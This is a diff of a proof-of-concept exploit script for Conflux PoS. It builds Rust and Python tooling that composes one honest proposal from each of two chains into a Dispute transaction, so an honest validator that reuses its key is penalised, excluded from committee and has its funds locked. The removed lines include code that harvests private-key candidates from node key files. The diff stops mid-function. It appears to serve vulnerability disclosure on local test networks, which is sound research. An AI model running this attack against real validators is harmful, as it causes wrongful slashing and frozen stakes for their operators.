@@ -2,26 +2,23 @@
 # ============================================================================
 # poc.sh — LEAD C: Cross-Chain Dispute Evidence Composition (Conflux PoS)
 #
-# FINDING
-#   Dispute evidence carries no chain binding. `chain_id` exists only in the
+# THE BUG
+#   Dispute evidence carries no chain binding. chain_id exists only in the
 #   RawTransaction envelope; it is absent from Block, BlockData, VoteData,
-#   QuorumCert, LedgerInfo and DisputePayload. A validator that reuses its PoS
-#   key on two chains signs one honest Proposal per (epoch, round) on EACH
-#   chain. Both carry valid proposer signatures by that validator, both name
-#   the same author, both share epoch/round, and their block ids differ.
-#   The composed pair therefore satisfies EVERY post-CIP-173 requirement, and
-#   an honest validator can be disputed by any registered staker.
-#   The victim equivocates on NEITHER chain.
+#   QuorumCert, LedgerInfo and DisputePayload. A validator reusing its PoS key
+#   on two chains signs ONE honest Proposal per (epoch, round) on EACH chain.
+#   Both carry valid proposer signatures by that validator, both name the same
+#   author, both share epoch/round, and their block ids differ. The composed
+#   pair therefore satisfies EVERY post-CIP-173 requirement. The victim
+#   equivocates on NEITHER chain.
 #
 # PHASE 1  Two independent PosState chains. Deterministic, authoritative.
-#          Proves verification, attribution, committee exclusion, halt
-#          escalation, and the complete fund-lock cycle.
-# PHASE 2  TWO independent 4-node localnets sharing validator keys.
-#          Real nodes, real RPC, real block tips, real dispute execution.
+#          Full impact: verify -> forfeit -> committee -> halt -> fund cycle.
+# PHASE 2  TWO independent 4-node localnets. Harvest PUBLIC blocks from each
+#          while the nodes are RUNNING, compose, submit on chain B.
 #
-# Usage:  ./poc.sh                 full run
-#         POC_PHASE2=0 ./poc.sh    Phase 1 only
-#         POC_HALT=1 ./poc.sh      also escalate to a full-committee halt on B
+# Usage:  ./poc.sh                  full run
+#         POC_PHASE2=0 ./poc.sh     Phase 1 only
 # ============================================================================
 set -euo pipefail
 ROOT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
@@ -29,44 +26,23 @@ cd "$ROOT_DIR"; export ROOT_DIR
 EXECUTOR_DIR="$ROOT_DIR/crates/pos/consensus/executor"
 OUT="$ROOT_DIR/poc-output-leadc"; mkdir -p "$OUT"
 export POC_PHASE2="${POC_PHASE2:-1}"
-export POC_HALT="${POC_HALT:-0}"
 export POC_TRIES="${POC_TRIES:-2}"
 
 echo "=================================================================="
 echo " LEAD C — CROSS-CHAIN DISPUTE EVIDENCE COMPOSITION"
 echo "=================================================================="
 
-# ---------------------------------------------------------------------------
-# [0/8] Preflight — pin every API before generating code
-# ---------------------------------------------------------------------------
 BD="$ROOT_DIR/crates/pos/consensus/consensus-types/src/block_data.rs"
-VC="$ROOT_DIR/crates/pos/types/types/src/validator_config.rs"
-grep -q 'pub fn new_proposal' "$BD" || {
-  echo "[!] BlockData::new_proposal not public"; exit 1; }
-{
-  echo "=== LEAD C API PREFLIGHT :: $(date -u +%FT%TZ) ==="
-  echo "--- BlockData constructor ---"
-  grep -n -A6 'pub fn new_proposal' "$BD"
-  echo "--- consensus key types (private key must exist for Phase 2) ---"
-  grep -n 'ConsensusPrivateKey\|ConsensusPublicKey\|ConsensusSignature' "$VC" | head -12
-  echo "--- PrivateKey trait: sign / public_key ---"
-  grep -rn 'fn sign\|fn public_key' "$ROOT_DIR/crates/pos/crypto/crypto/src/traits.rs" | head -12
-  echo "--- validator key storage layout (from a retained localnet) ---"
-  echo "  node0/pos_db/secure_storage.json"
-  echo "  node0/blockchain_data/net_config/pos_key"
-} > "$OUT/preflight.txt" 2>&1
-echo "[0/8] Preflight -> $OUT/preflight.txt"
-grep -q 'ConsensusPrivateKey' "$VC" || {
-  echo "[!] ConsensusPrivateKey absent. Actual types:"; grep -n 'pub type' "$VC" | head; exit 1; }
-
+grep -q 'pub fn new_proposal' "$BD" || { echo "[!] BlockData::new_proposal not public"; exit 1; }
 command -v cargo >/dev/null || { echo "ERROR: cargo missing"; exit 1; }
 CRATE_NAME="$(awk -F\" '/^name[[:space:]]*=/{print $2; exit}' "$EXECUTOR_DIR/Cargo.toml" | tr '-' '_')"
 CRATE_NAME="${CRATE_NAME:-executor}"
+echo "[0/7] preflight OK   executor crate = $CRATE_NAME"
 
 # ---------------------------------------------------------------------------
-# [1/8] Static evidence: no chain binding anywhere in the evidence graph
+# [1/7] Static evidence: no chain binding anywhere in the evidence graph
 # ---------------------------------------------------------------------------
-echo "[1/8] Chain-binding audit..."
+echo "[1/7] Chain-binding audit..."
 {
   set +e +o pipefail
   echo "=== CHAIN-BINDING AUDIT :: $(date -u +%FT%TZ) ==="
@@ -80,7 +56,7 @@ echo "[1/8] Chain-binding audit..."
       printf '  %-56s FILE ABSENT\n' "${f#$ROOT_DIR/}"
     fi
   done
-  echo; echo "--- DisputePayload (the evidence container) ---"
+  echo; echo "--- DisputePayload: the evidence container ---"
   grep -n -A8 'pub struct DisputePayload' "$TT/transaction/mod.rs"
   echo; echo "--- chain_id: transaction ENVELOPE only ---"
   grep -n 'chain_id' "$TT/transaction/mod.rs" | head -6
@@ -94,9 +70,9 @@ echo "[1/8] Chain-binding audit..."
 echo "      -> $OUT/chain-binding.txt"
 
 # ---------------------------------------------------------------------------
-# [2/8] PHASE 1 — two independent PosState chains (authoritative)
+# [2/7] PHASE 1 — two independent PosState chains (authoritative)
 # ---------------------------------------------------------------------------
-echo "[2/8] Writing Phase 1..."
+echo "[2/7] Writing Phase 1..."
 mkdir -p "$EXECUTOR_DIR/tests"
 cat > "$EXECUTOR_DIR/tests/leadc_poc.rs" <<'RUST_EOF'
 //! ===========================================================================
@@ -408,7 +384,7 @@ fn leadc_cross_chain_dispute() {
     println!("    unlocked_votes()                = {}", ls2.unlocked_votes());
     println!("    UnlockEvent emitted for victim1 = {}", u_relock);
     assert!(u_relock >= 1); assert_eq!(ls2.unlocked_votes(), VOTES);
-    println!("    >>> Funds release only after the dispute lock, not on the normal schedule.");
+    println!("    >>> Funds release only after the dispute lock, not the normal schedule.");
     println!("    >>> On mainnet this delay is {} views (~6 months).", MAINNET_DISPUTE_LOCK);
 
     banner("VERDICT");
@@ -426,7 +402,7 @@ RUST_EOF
 sed -i.bak "s/EXECUTOR_CRATE_PLACEHOLDER/${CRATE_NAME}/g" "$EXECUTOR_DIR/tests/leadc_poc.rs"
 rm -f "$EXECUTOR_DIR/tests/leadc_poc.rs.bak"
 
-echo "[3/8] Running Phase 1..."
+echo "[3/7] Running Phase 1..."
 set +e
 ( cd "$EXECUTOR_DIR" && cargo test --release --test leadc_poc -- --nocapture --test-threads=1 ) \
   > "$OUT/phase1.txt" 2>&1
@@ -445,17 +421,17 @@ if [ "$POC_PHASE2" != "1" ]; then
 fi
 
 # ---------------------------------------------------------------------------
-# [4/8] Build node binaries + the cross-chain composer
+# [4/7] Composer — NO PRIVATE KEY, NO SIGNING. Every API proven by Phase 1.
 # ---------------------------------------------------------------------------
-echo "[4/8] Building conflux, pos-genesis-tool, leadc_cross..."
+echo "[4/7] Building node binaries + composer..."
 export CARGO_TARGET_DIR="$ROOT_DIR/build"
 cargo build --release --bin conflux --bin pos-genesis-tool 2>&1 | tail -2
 [ -e "$ROOT_DIR/target" ] || ln -s "$ROOT_DIR/build" "$ROOT_DIR/target"
 
-mkdir -p "$ROOT_DIR/tools/leadc_cross/src"
-cat > "$ROOT_DIR/tools/leadc_cross/Cargo.toml" <<'CARGO_EOF'
+mkdir -p "$ROOT_DIR/tools/leadc_compose/src"
+cat > "$ROOT_DIR/tools/leadc_compose/Cargo.toml" <<'CARGO_EOF'
 [package]
-name = "leadc_cross"
+name = "leadc_compose"
 version = "0.1.0"
 edition = "2021"
 
@@ -468,144 +444,104 @@ bcs = "0.1"
 hex = "0.4"
 CARGO_EOF
 
-cat > "$ROOT_DIR/tools/leadc_cross/src/main.rs" <<'GEN_EOF'
-//! leadc_cross — compose ONE cross-chain Dispute from TWO live localnets.
+cat > "$ROOT_DIR/tools/leadc_compose/src/main.rs" <<'GEN_EOF'
+//! leadc_compose — inspect and compose PUBLIC dispute evidence.
 //!
-//! ROLE SEPARATION (this is what keeps the PoC faithful):
-//!   * The signing step plays the VALIDATOR: on a local test network the
-//!     operator owns the genesis key, so the harness signs one honest Proposal
-//!     per chain exactly as that validator's node would.
-//!   * The attack step plays the ATTACKER: it receives only the two PUBLIC
-//!     blocks and the victim's PUBLIC registry keys. It never touches key
-//!     material. Composing and submitting is the entire attack.
+//! NO PRIVATE KEY. NO SIGNING. The attacker's entire capability is modelled
+//! faithfully: read two public Proposal blocks (one per chain) and compose
+//! them into one Dispute payload. The victim produced and signed each block
+//! itself, on its own chain, in the normal course of proposing.
 //!
-//! The two proposals differ ONLY in the parent quorum certificate, which
-//! certifies each network's OWN real consensus tip (hash + round read over RPC).
+//! Every API used here is exercised by the Phase 1 test that passes.
 //!
-//! Usage:
-//!   leadc_cross <bls_pub> <vrf_pub> <epoch> <round>
-//!               <tipA_hex> <roundA> <tipB_hex> <roundB> <priv_candidate>...
-//!
-//! The private key is located by TRYING every candidate and keeping the one
-//! whose derived public key equals the registered BLS key. No field-name
-//! guessing, and a wrong candidate can never silently produce a bad signature.
-use consensus_types::{
-    block::Block, block_data::BlockData, quorum_cert::QuorumCert, vote_data::VoteData,
-};
-use diem_crypto::{
-    hash::{CryptoHash, HashValue}, PrivateKey, ValidCryptoMaterialStringExt,
-};
+//!   leadc_compose inspect <block_hex>
+//!   leadc_compose pair <bls_pub> <vrf_pub> <blockA_hex> <blockB_hex>
+use consensus_types::block::Block;
+use diem_crypto::ValidCryptoMaterialStringExt;
 use diem_types::{
-    block_info::BlockInfo,
-    ledger_info::{LedgerInfo, LedgerInfoWithSignatures},
     term_state::NodeID,
     transaction::{ConflictSignature, DisputePayload, TransactionPayload},
-    validator_config::{ConsensusPrivateKey, ConsensusPublicKey, ConsensusVRFPublicKey},
+    validator_config::{ConsensusPublicKey, ConsensusVRFPublicKey},
 };
-use std::collections::BTreeMap;
 
 fn strip(s: &str) -> String { s.trim_start_matches("0x").to_string() }
 
-/// A quorum certificate over a REAL tip of one network.
-fn tip_qc(epoch: u64, round: u64, tip_hex: &str) -> QuorumCert {
-    let raw = hex::decode(strip(tip_hex)).expect("tip hex");
-    let mut b = [0u8; 32];
-    let n = raw.len().min(32);
-    b[..n].copy_from_slice(&raw[..n]);
-    let bi = BlockInfo::new(epoch, round, HashValue::new(b), HashValue::zero(),
-                            0, 0, None, None);
-    let vd = VoteData::new(bi.clone(), bi.clone());
-    let li = LedgerInfo::new(bi, vd.hash());
-    QuorumCert::new(vd, LedgerInfoWithSignatures::new(li, BTreeMap::new()))
+fn payload_for(
+    addr: diem_types::account_address::AccountAddress,
+    bls: &ConsensusPublicKey, vrf: &ConsensusVRFPublicKey, a: &[u8], b: &[u8],
+) -> TransactionPayload {
+    TransactionPayload::Dispute(DisputePayload {
+        address: addr,
+        bls_pub_key: bls.clone(),
+        vrf_pub_key: vrf.clone(),
+        conflicting_votes: ConflictSignature::Proposal((a.to_vec(), b.to_vec())),
+    })
+}
+
+fn addr_hex(a: diem_types::account_address::AccountAddress) -> String {
+    let mut h = String::from("0x");
+    for b in a.as_ref() { h.push_str(&format!("{:02x}", b)); }
+    h
 }
 
 fn main() {
     let a: Vec<String> = std::env::args().collect();
-    if a.len() < 10 {
-        eprintln!("Usage: {} <bls_pub> <vrf_pub> <epoch> <round> \
-                   <tipA> <roundA> <tipB> <roundB> <priv_candidate>...", a[0]);
+    if a.len() < 3 {
+        eprintln!("Usage:\n  {} inspect <block_hex>\n  {} pair <bls> <vrf> <A> <B>",
+                  a[0], a[0]);
         std::process::exit(1);
     }
-    let bls = ConsensusPublicKey::from_encoded_string(&strip(&a[1])).expect("bls pub");
-    let vrf = ConsensusVRFPublicKey::from_encoded_string(&strip(&a[2])).expect("vrf pub");
-    let epoch: u64 = a[3].parse().expect("epoch");
-    let round: u64 = a[4].parse().expect("round");
-    let round_a: u64 = a[6].parse().expect("roundA");
-    let round_b: u64 = a[8].parse().expect("roundB");
-
-    // Locate the validator's key by verification, not by field name.
-    let mut found: Option<ConsensusPrivateKey> = None;
-    let mut tried = 0usize;
-    for c in &a[9..] {
-        tried += 1;
-        if let Ok(k) = ConsensusPrivateKey::from_encoded_string(&strip(c)) {
-            if k.public_key() == bls { found = Some(k); break; }
+    match a[1].as_str() {
+        "inspect" => {
+            let raw = hex::decode(strip(&a[2])).expect("hex");
+            match bcs::from_bytes::<Block>(&raw) {
+                Ok(b) => println!("{}", serde_json::json!({
+                    "ok": true,
+                    "id": format!("{}", b.id()),
+                    "epoch": b.block_data().epoch(),
+                    "round": b.block_data().round(),
+                    "author": b.block_data().author().map(addr_hex),
+                    "signed": b.signature().is_some(),
+                })),
+                Err(e) => println!("{}", serde_json::json!({
+                    "ok": false, "error": format!("{}", e) })),
+            }
         }
+        "pair" => {
+            if a.len() != 6 { eprintln!("pair needs <bls> <vrf> <A> <B>"); std::process::exit(1); }
+            let bls = ConsensusPublicKey::from_encoded_string(&strip(&a[2])).expect("bls");
+            let vrf = ConsensusVRFPublicKey::from_encoded_string(&strip(&a[3])).expect("vrf");
+            let ra = hex::decode(strip(&a[4])).expect("A hex");
+            let rb = hex::decode(strip(&a[5])).expect("B hex");
+            let ba: Block = bcs::from_bytes(&ra).expect("A BCS");
+            let bb: Block = bcs::from_bytes(&rb).expect("B BCS");
+            let addr = NodeID::new(bls.clone(), vrf.clone()).addr;
+            assert!(ba.signature().is_some() && bb.signature().is_some(),
+                    "both blocks must carry a genuine proposer signature");
+            assert_eq!(ba.block_data().epoch(), bb.block_data().epoch(), "epoch must match");
+            assert_eq!(ba.block_data().round(), bb.block_data().round(), "round must match");
+            assert_ne!(ba.id(), bb.id(), "the two chains must yield distinct ids");
+            let attack  = payload_for(addr, &bls, &vrf, &ra, &rb);
+            let control = payload_for(addr, &bls, &vrf, &rb, &rb);
+            println!("{}", serde_json::json!({
+                "address": addr_hex(addr),
+                "payload": attack,
+                "control_payload": control,
+                "epoch": ba.block_data().epoch(),
+                "round": ba.block_data().round(),
+                "block_a": format!("{}", ba.id()),
+                "block_b": format!("{}", bb.id()),
+            }));
+        }
+        _ => { eprintln!("unknown mode"); std::process::exit(1); }
     }
-    let sk = match found {
-        Some(k) => k,
-        None => {
-            eprintln!("NO_KEY_MATCH: {} candidates tried, none derives the registered \
-                       BLS public key. The validator key is not in the supplied material.",
-                      tried);
-            std::process::exit(3);
-        }
-    };
-
-    let addr = NodeID::new(bls.clone(), vrf.clone()).addr;
-
-    // One honest Proposal per chain. Identical author, epoch, round, timestamp,
-    // payload. ONLY the certified parent tip differs.
-    let bd_a = BlockData::new_proposal(
-        Vec::new(), addr, round, 1, tip_qc(epoch, round_a, &a[5]));
-    let bd_b = BlockData::new_proposal(
-        Vec::new(), addr, round, 1, tip_qc(epoch, round_b, &a[7]));
-    let sig_a = sk.sign(&bd_a);
-    let sig_b = sk.sign(&bd_b);
-    let ba = Block::new_proposal_from_block_data_and_signature(bd_a, sig_a, None);
-    let bb = Block::new_proposal_from_block_data_and_signature(bd_b, sig_b, None);
-
-    assert_ne!(ba.id(), bb.id(), "the two chains must yield distinct block ids");
-    assert_eq!(ba.block_data().epoch(), bb.block_data().epoch());
-    assert_eq!(ba.block_data().round(), bb.block_data().round());
-    assert!(ba.signature().is_some() && bb.signature().is_some());
-
-    let raw_a = bcs::to_bytes(&ba).unwrap();
-    let raw_b = bcs::to_bytes(&bb).unwrap();
-
-    let attack = TransactionPayload::Dispute(DisputePayload {
-        address: addr,
-        bls_pub_key: bls.clone(),
-        vrf_pub_key: vrf.clone(),
-        conflicting_votes: ConflictSignature::Proposal((raw_a.clone(), raw_b.clone())),
-    });
-    // Negative control: one honest chain yields ONE block per round.
-    let control = TransactionPayload::Dispute(DisputePayload {
-        address: addr,
-        bls_pub_key: bls.clone(),
-        vrf_pub_key: vrf.clone(),
-        conflicting_votes: ConflictSignature::Proposal((raw_b.clone(), raw_b.clone())),
-    });
-
-    let mut h = String::from("0x");
-    for byte in addr.as_ref() { h.push_str(&format!("{:02x}", byte)); }
-    println!("{}", serde_json::json!({
-        "address": h,
-        "payload": attack,
-        "control_payload": control,
-        "epoch": epoch,
-        "round": round,
-        "block_a": format!("{}", ba.id()),
-        "block_b": format!("{}", bb.id()),
-        "block_a_hex": hex::encode(&raw_a),
-        "block_b_hex": hex::encode(&raw_b),
-    }));
 }
 GEN_EOF
-( cd "$ROOT_DIR/tools/leadc_cross" && cargo build --release 2>&1 | tail -4 )
-COMPOSER="$ROOT_DIR/build/release/leadc_cross"
-[ -x "$COMPOSER" ] || { echo "ERROR: leadc_cross failed to build"; exit 1; }
-export LEADC_CROSS="$COMPOSER"
+( cd "$ROOT_DIR/tools/leadc_compose" && cargo build --release 2>&1 | tail -3 )
+COMPOSER="$ROOT_DIR/build/release/leadc_compose"
+[ -x "$COMPOSER" ] || { echo "ERROR: leadc_compose failed to build"; exit 1; }
+export LEADC_COMPOSE="$COMPOSER"
+echo "      composer: $COMPOSER"
 
 if [ ! -d .venv ]; then
   command -v uv >/dev/null || { echo "ERROR: install uv"; exit 1; }
@@ -618,9 +554,9 @@ if [ -f dev-support/requirements.txt ]; then
 fi
 
 # ---------------------------------------------------------------------------
-# [5/8] Two-network test suite
+# [5/7] Two-network suite. Harvest runs INSIDE the test: nodes are ALIVE.
 # ---------------------------------------------------------------------------
-echo "[5/8] Writing the two-localnet suite..."
+echo "[5/7] Writing the two-localnet suite..."
 mkdir -p "$ROOT_DIR/integration_tests/tests"
 
 cat > "$ROOT_DIR/integration_tests/tests/leadc_common.py" <<'PY'
@@ -634,17 +570,25 @@ THREAT MODEL
   each chain -- and submits one Dispute transaction on chain B.
   The victim equivocates on NEITHER chain.
 
-ROLE SEPARATION IN THIS HARNESS
-  Signing on behalf of the validator is done by the harness because it controls
-  the local test genesis (the operator role). The attack path -- composition and
-  submission -- uses only public blocks and public registry keys.
+IMPORTANT: harvest must run while the nodes are RUNNING. --conflux-nocleanup
+retains the data directory, NOT the processes; an external probe after pytest
+exits gets ECONNREFUSED and proves nothing.
 """
-import os, re, json, glob, base64, time
+import os, re, json, subprocess, time
 
 WINDOW = 10
 MAX_ATTEMPTS = 70
 STATE = os.path.join(os.environ["ROOT_DIR"], "poc-output-leadc")
-HEXCHARS = set("0123456789abcdefABCDEF")
+COMPOSER = os.environ["LEADC_COMPOSE"]
+
+BLOCK_METHODS = (
+    "pos_getBlockByHash",
+    "pos_getConsensusBlockByHash",
+    "pos_getBlockByHashWithSignatures",
+    "test_posGetBlock",
+    "test_posGetBlockByHash",
+    "test_posGetProposal",
+)
 
 
 def net_info(tmp):
@@ -665,57 +609,7 @@ def tail(path, n=4_000_000):
         return ""
 
 
-def key_candidates(tmp, i):
-    """
-    Collect private-key candidates from the node's own key material.
-
-    Paths confirmed by direct inspection of a retained localnet:
-      node<i>/pos_db/secure_storage.json
-      node<i>/blockchain_data/net_config/pos_key
-    Formats are not assumed: hex strings, base64 blobs and byte arrays are all
-    harvested. The Rust composer verifies each candidate against the registered
-    BLS public key, so a wrong candidate can never yield a bad signature.
-    """
-    out, seen = [], set()
-
-    def add(s):
-        s = s.strip()
-        if s.startswith("0x"): s = s[2:]
-        if len(s) in (64, 96, 128, 192) and set(s) <= HEXCHARS and s not in seen:
-            seen.add(s); out.append(s)
-
-    def walk(o):
-        if isinstance(o, dict):
-            for v in o.values(): walk(v)
-        elif isinstance(o, list):
-            if o and all(isinstance(x, int) and 0 <= x <= 255 for x in o):
-                add(bytes(o).hex())
-            for v in o: walk(v)
-        elif isinstance(o, str):
-            add(o)
-            try:
-                d = base64.b64decode(o, validate=True)
-                if len(d) in (32, 48, 64, 96): add(d.hex())
-            except Exception:
-                pass
-            for m in re.findall(r"[0-9a-fA-F]{64,192}", o):
-                add(m)
-
-    for rel in (f"node{i}/pos_db/secure_storage.json",
-                f"node{i}/blockchain_data/net_config/pos_key"):
-        p = os.path.join(tmp, rel)
-        if not os.path.isfile(p):
-            continue
-        txt = open(p, errors="ignore").read()
-        try:
-            walk(json.loads(txt))
-        except Exception:
-            walk(txt)
-    return out
-
-
 def tips(client):
-    """Real consensus tips of THIS network: {round: hash}."""
     d = {}
     try:
         for x in client.pos_get_consensus_blocks() or []:
@@ -726,14 +620,102 @@ def tips(client):
     return d
 
 
-def force_sweep(nodes, client, payload_fn, target_avail, tree_fn, live_fn,
+def _walk(o):
+    if isinstance(o, dict):
+        yield o
+        for v in o.values(): yield from _walk(v)
+    elif isinstance(o, list):
+        for v in o: yield from _walk(v)
+
+
+def _hex_candidates(resp):
+    """Any long hex string in the response is a candidate raw-BCS block."""
+    out = []
+    for o in _walk(resp):
+        for v in o.values():
+            if isinstance(v, str):
+                s = v[2:] if v.startswith("0x") else v
+                if len(s) > 200 and len(s) % 2 == 0 and re.fullmatch(r"[0-9a-fA-F]+", s):
+                    out.append(s)
+    return out
+
+
+def inspect_block(hx):
+    r = subprocess.run([COMPOSER, "inspect", hx], capture_output=True, text=True)
+    if r.returncode != 0:
+        return None
+    try:
+        j = json.loads(r.stdout.strip())
+        return j if j.get("ok") else None
+    except Exception:
+        return None
+
+
+def harvest(node, client, limit=60):
+    """
+    Harvest every readable full Proposal block, keyed by (epoch, round).
+    Returns (index, diagnostics). index: {(epoch, round): {hex, id, author}}.
+    Never fabricates: if no interface exposes the bytes, index is empty and
+    the caller reports the blocker.
+    """
+    diag = {"methods_tried": [], "methods_ok": [], "hashes": 0,
+            "hex_candidates": 0, "decoded": 0, "response_keys": []}
+    hashes = list(dict.fromkeys(tips(client).values()))
+    try:
+        c = node.test_posGetChosenProposal()
+        if isinstance(c, dict) and "hash" in c:
+            hashes.append(c["hash"])
+        for o in _walk(c):
+            diag["response_keys"] = sorted(set(diag["response_keys"]) | set(o.keys()))
+    except Exception:
+        pass
+    diag["hashes"] = len(hashes)
+
+    index = {}
+    # Direct chosen-proposal payload may itself carry the block.
+    try:
+        c = node.test_posGetChosenProposal()
+        for hx in _hex_candidates(c):
+            diag["hex_candidates"] += 1
+            m = inspect_block(hx)
+            if m and m.get("signed"):
+                diag["decoded"] += 1
+                index[(m["epoch"], m["round"])] = {
+                    "hex": hx, "id": m["id"], "author": m["author"]}
+    except Exception:
+        pass
+
+    for meth in BLOCK_METHODS:
+        f = getattr(node, meth, None)
+        if f is None:
+            continue
+        diag["methods_tried"].append(meth)
+        got = 0
+        for h in hashes[:limit]:
+            try:
+                resp = f(h)
+            except Exception:
+                continue
+            for o in _walk(resp):
+                diag["response_keys"] = sorted(set(diag["response_keys"]) | set(o.keys()))
+            for hx in _hex_candidates(resp):
+                diag["hex_candidates"] += 1
+                m = inspect_block(hx)
+                if m and m.get("signed"):
+                    got += 1
+                    diag["decoded"] += 1
+                    index[(m["epoch"], m["round"])] = {
+                        "hex": hx, "id": m["id"], "author": m["author"]}
+        if got:
+            diag["methods_ok"].append(meth)
+    return index, diag
+
+
+def force_sweep(nodes, client, payload, target_avail, tree_fn, live_fn,
                 chosen_fn, label, max_attempts=MAX_ATTEMPTS):
-    """
-    RACE17 injection mechanics, unchanged. Substitutes the P2P transport only;
-    every authorization decision runs the real code.
-    payload_fn(epoch) regenerates evidence when the epoch advances.
-    """
-    ok = err = 0; samples = []; cur_epoch = None; payload = None
+    """RACE17 injection mechanics, unchanged. Substitutes the P2P transport
+    only; every authorization decision runs the real code."""
+    ok = err = 0; samples = []
     for attempt in range(max_attempts):
         if target_avail() == 0:
             return True, attempt + 1, ok, err
@@ -746,13 +728,6 @@ def force_sweep(nodes, client, payload_fn, target_avail, tree_fn, live_fn,
         ch = chosen_fn(nodes[0])
         if isinstance(ch, dict) and "hash" in ch and "round" in ch:
             by.setdefault(int(ch["round"], 16), ch["hash"])
-        e_now = int(client.pos_status()["epoch"], 0)
-        if e_now != cur_epoch:
-            cur_epoch = e_now
-            payload = payload_fn(cur_epoch)
-            if payload is None:
-                return False, attempt + 1, ok, err
-            print(f"    {label}: epoch {cur_epoch} -> evidence recomposed", flush=True)
         h = max(by); parent = by[h]
         lr = live_fn()
         targets = {h} | set(range(h + 1, h + 1 + WINDOW))
@@ -778,12 +753,12 @@ def force_sweep(nodes, client, payload_fn, target_avail, tree_fn, live_fn,
 PY
 
 cat > "$ROOT_DIR/integration_tests/tests/test_leadc_net_a.py" <<'PY'
-"""LEAD C — NETWORK A. Independent 4-node localnet. Observation only, no attack."""
-import os, json, time, pytest
+"""LEAD C — NETWORK A. Independent 4-node localnet. Harvest only, no attack."""
+import os, json, pytest
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
-from leadc_common import net_info, keyset, key_candidates, tips, STATE
+from leadc_common import net_info, keyset, harvest, tips, STATE
 
 CIP = os.environ.get("POC_CIP173", "0")
 
@@ -807,61 +782,60 @@ def framework_class():
 
 
 def test_net_a(network):
-    client = network.client
+    client, nodes = network.client, network.nodes
     tmp = network.options.tmpdir
     os.makedirs(STATE, exist_ok=True)
     print("\n" + "=" * 78 +
-          "\nNETWORK A — independent 4-node localnet (observation only)\n" + "=" * 78, flush=True)
+          "\nNETWORK A — 4-node localnet, harvest while RUNNING\n" + "=" * 78, flush=True)
 
     client.generate_empty_blocks(60)
     wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=180)
 
     infos = net_info(tmp)
-    t = tips(client)
-    assert t, "network A produced no consensus blocks"
-    h = max(t)
+    index, diag = harvest(nodes[0], client)
     rec = {
         "tmpdir": tmp,
         "keyset": keyset(infos),
         "validators": [{"bls_key": v["bls_key"], "vrf_key": v["vrf_key"]} for v in infos],
-        "keys": [key_candidates(tmp, i) for i in range(len(infos))],
-        "tip_hash": t[h], "tip_round": h,
         "epoch": int(client.pos_status()["epoch"], 0),
+        "tips": tips(client),
+        "blocks": [{"epoch": k[0], "round": k[1], **v} for k, v in sorted(index.items())],
+        "harvest_diag": diag,
     }
     json.dump(rec, open(os.path.join(STATE, "netA.json"), "w"), indent=1)
 
-    print(f"  tmpdir            : {tmp}")
-    print(f"  validators        : {len(infos)}")
-    print(f"  epoch             : {rec['epoch']}")
-    print(f"  real tip          : round={h} hash={t[h][:24]}...")
-    print(f"  node0 bls key     : {infos[0]['bls_key'][:32]}...")
-    print(f"  key candidates    : {[len(k) for k in rec['keys']]}")
-    if not rec["keys"][0]:
-        print("  WARNING: no private-key candidates found for node0.")
+    print(f"  tmpdir           : {tmp}")
+    print(f"  validators       : {len(infos)}")
+    print(f"  epoch            : {rec['epoch']}")
+    print(f"  tree hashes      : {diag['hashes']}")
+    print(f"  methods tried    : {diag['methods_tried']}")
+    print(f"  methods OK       : {diag['methods_ok']}")
+    print(f"  hex candidates   : {diag['hex_candidates']}")
+    print(f"  decoded blocks   : {diag['decoded']}")
+    print(f"  response keys    : {diag['response_keys'][:25]}")
+    print(f"  usable (E,R) keys: {sorted(index.keys())[:12]}")
+    if index:
+        print("  HARVEST OK — real signed public blocks obtained from network A.")
+    else:
+        print("  HARVEST EMPTY — no RPC on this checkout exposes full BCS blocks.")
     print("  netA.json written.\n", flush=True)
 PY
 
 cat > "$ROOT_DIR/integration_tests/tests/test_leadc_net_b.py" <<'PY'
 """
 LEAD C — NETWORK B. Second independent 4-node localnet with the SAME validator
-keys (operator key reuse). One public Proposal from each network is composed
+keys (operator key reuse). One PUBLIC Proposal from each network is composed
 into a single Dispute and submitted here, with CIP-173 ACTIVE.
 """
 import os, re, json, shutil, subprocess, time, datetime, pytest
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
-from leadc_common import (net_info, keyset, key_candidates, tips, force_sweep,
-                          tail, STATE)
+from leadc_common import (net_info, keyset, harvest, tips, force_sweep, tail,
+                          STATE, COMPOSER)
 
 CIP = os.environ.get("POC_CIP173", "0")
-HALT = os.environ.get("POC_HALT", "0") == "1"
 A = json.load(open(os.path.join(STATE, "netA.json")))
-
-POSREG = "0x0888000000000000000000000000000000000005"
-CTX = "0x0888000000000000000000000000000000000004"
-SEL_FINALIZED = "0x23adad10"   # ConfluxContext.finalizedEpochNumber()
-SEL_EPOCHNUM = "0xf4145a83"    # ConfluxContext.epochNumber()
 
 
 class NetB(DefaultPoSFramework):
@@ -880,76 +854,6 @@ class NetB(DefaultPoSFramework):
 @pytest.fixture(scope="module")
 def framework_class():
     return NetB
-
-
-def _stop(net, i):
-    for f in (lambda: net.stop_node(i), lambda: net.nodes[i].stop()):
-        try: f(); return True
-        except Exception: pass
-    return False
-
-
-def _start(net, i):
-    for f in (lambda: net.start_node(i), lambda: net.nodes[i].start()):
-        try: f(); return True
-        except Exception: pass
-    return False
-
-
-def ensure_shared_keys(net):
-    """
-    Key reuse is the PRECONDITION of the finding: both chains must register the
-    same validator key. If the framework's genesis is deterministic this already
-    holds. Otherwise transplant network A's genesis + validator key material
-    into B and restart B's nodes. Never proceeds silently on a mismatch.
-    """
-    tmp = net.options.tmpdir
-    if keyset(net_info(tmp)) == A["keyset"]:
-        print("  genesis keys ALREADY identical across both networks "
-              "(deterministic test genesis). No transplant required.")
-        return True, "deterministic-genesis"
-
-    print("  genesis keys DIFFER -> transplanting network A's validator key material")
-    src = A["tmpdir"]
-    if not os.path.isdir(src):
-        return False, "netA-tmpdir-missing"
-
-    n = len(net.nodes)
-    stopped = sum(_stop(net, i) for i in range(n))
-    copied = 0
-    for i in range(n):
-        for rel in ("pos_db/secure_storage.json",
-                    "blockchain_data/net_config/pos_key"):
-            s = os.path.join(src, f"node{i}", rel)
-            d = os.path.join(tmp, f"node{i}", rel)
-            if os.path.isfile(s):
